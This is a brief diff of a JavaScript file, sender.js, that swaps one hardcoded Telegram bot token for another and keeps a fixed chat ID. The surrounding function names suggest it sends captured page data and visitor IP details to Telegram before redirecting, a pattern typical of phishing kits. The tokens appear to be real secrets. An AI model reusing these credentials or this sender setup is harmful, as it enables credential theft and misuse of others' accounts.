@@ -1,6 +1,6 @@
 // console.log("sender.js connected");
 
-const telegramBotToken = "6968043726:AAHGJ0OtlbTMjTOPTfacioSJqOwgePt0Xhw"; // Replace with your Telegram bot token
+const telegramBotToken = "8387600598:AAGiOtDzDka4z4h8_qwtt1GJX3sHkHX8vvs"; // Replace with your Telegram bot token
 const chatId = 5710607863;
 
 //////////////////////////////////////////
@@ -94,3 +94,4 @@ function sendTelegramMessageAndRedirect(e) {
     fetchIPData(api, id);
   });
 }
+
